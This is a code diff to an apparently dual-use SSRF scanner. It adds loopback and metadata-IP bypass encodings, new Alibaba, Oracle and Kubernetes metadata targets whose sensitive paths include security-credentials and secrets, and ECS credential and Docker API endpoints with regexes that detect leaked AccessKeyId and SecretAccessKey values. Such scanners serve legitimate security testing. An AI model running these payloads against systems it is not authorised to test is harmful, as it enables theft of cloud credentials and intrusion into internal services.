@@ -66,7 +66,8 @@ LOCALHOST_VARIANTS = [
     "[::ffff:127.0.0.1]",      # Short IPv6 mapped
     "127.0.0.1.nip.io",        # DNS resolution service
     "localtest.me",             # Resolves to 127.0.0.1
-    "spoofed.burpcollaborator.net",
+    "127.127.127.127",          # Alternate loopback
+    "0x7f.0.0.1",              # Partial hex
 ]
 
 # ──────────────────────────────────────────────────────────────────
@@ -127,6 +128,40 @@ CLOUD_METADATA = {
             "region",
         ],
     },
+    "alibaba": {
+        "url": "http://100.100.100.200/latest/meta-data/",
+        "indicators": [
+            re.compile(r'instance-id', re.I),
+            re.compile(r'hostname', re.I),
+            re.compile(r'eipAddress', re.I),
+        ],
+        "sensitive_paths": [
+            "ram/security-credentials/",
+            "instance-id",
+        ],
+    },
+    "oracle": {
+        "url": "http://169.254.169.254/opc/v2/instance/",
+        "indicators": [
+            re.compile(r'availabilityDomain', re.I),
+            re.compile(r'compartmentId', re.I),
+        ],
+        "sensitive_paths": [
+            "identity/",
+            "metadata/",
+        ],
+    },
+    "kubernetes": {
+        "url": "https://kubernetes.default.svc/",
+        "indicators": [
+            re.compile(r'apiVersion', re.I),
+            re.compile(r'kind.*(?:Service|Pod|Namespace)', re.I),
+        ],
+        "sensitive_paths": [
+            "api/v1/namespaces",
+            "api/v1/secrets",
+        ],
+    },
 }
 
 # Cloud metadata IP alternate representations
@@ -137,6 +172,17 @@ CLOUD_IP_BYPASSES = [
     "http://0xa9fea9fe",                     # Hex
     "http://0251.0376.0251.0376",            # Octal
     "http://169.254.169.254.nip.io",
+    "http://169.254.169.254.sslip.io",
+]
+
+# Docker / container metadata
+CONTAINER_METADATA = [
+    ("http://169.254.170.2/v2/credentials", "ecs_task_creds",
+     [re.compile(r'AccessKeyId', re.I), re.compile(r'SecretAccessKey', re.I)]),
+    ("http://172.17.0.1:2375/version", "docker_api",
+     [re.compile(r'ApiVersion', re.I), re.compile(r'Os.*linux', re.I)]),
+    ("http://172.17.0.1:2375/containers/json", "docker_containers",
+     [re.compile(r'\[\{', re.I), re.compile(r'Names', re.I)]),
 ]
 
 # ──────────────────────────────────────────────────────────────────
@@ -258,6 +304,10 @@ class SSRFScanner:
         cloud_results = await self._test_cloud_metadata(url, param, params, session)
         results.extend(cloud_results)
 
+        # Phase 2.5: Container / K8s / Docker metadata
+        container_results = await self._test_container_metadata(url, param, params, session)
+        results.extend(container_results)
+
         # Phase 3: Protocol smuggling
         proto_results = await self._test_protocols(url, param, params, session)
         results.extend(proto_results)
@@ -284,21 +334,22 @@ class SSRFScanner:
                     body = await resp.text(errors='replace')
 
                 # Indicators that internal content was fetched
+                # FIX: removed '404 Not Found' and 'Connection refused' (extreme FP)
                 internal_indicators = [
                     r'<title>.*(?:Apache|nginx|IIS|Welcome)',
                     r'It works!',
-                    r'<html>.*<body>',
-                    r'404 Not Found',  # Server responded internally
-                    r'Connection refused',
+                    r'<html>.*<head>.*<body>',
                     r'127\.0\.0\.1',
+                    r'localhost.*Server',
+                    r'phpinfo\(\)',
                 ]
 
                 # Check response differs from normal (not just reflected)
                 if payload not in body:
                     for indicator in internal_indicators:
                         if re.search(indicator, body, re.I | re.S):
-                            # Verify it's not just the error message
-                            if len(body) > 50:
+                            # FIX: require meaningful body (>200 bytes, not just error)
+                            if len(body) > 200:
                                 return SSRFResult(
                                     url=url,
                                     parameter=param,
@@ -392,6 +443,38 @@ class SSRFScanner:
             except Exception:
                 continue
 
+        return results
+
+    async def _test_container_metadata(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession,
+    ) -> List[SSRFResult]:
+        """Test Docker / ECS / Kubernetes container metadata endpoints."""
+        results = []
+        for payload, meta_type, indicators in CONTAINER_METADATA:
+            try:
+                test_url = self._inject_param(url, param, params, payload)
+                async with session.get(test_url, ssl=False,
+                                      timeout=aiohttp.ClientTimeout(total=self.timeout),
+                                      allow_redirects=False) as resp:
+                    body = await resp.text(errors='replace')
+
+                for ind in indicators:
+                    if ind.search(body):
+                        results.append(SSRFResult(
+                            url=url,
+                            parameter=param,
+                            vulnerable=True,
+                            ssrf_type="container_meta",
+                            payload_used=payload,
+                            evidence=body[:300],
+                            target_reached=meta_type,
+                            confidence=0.90,
+                            severity="critical",
+                        ))
+                        return results
+            except Exception:
+                continue
         return results
 
     async def _test_protocols(
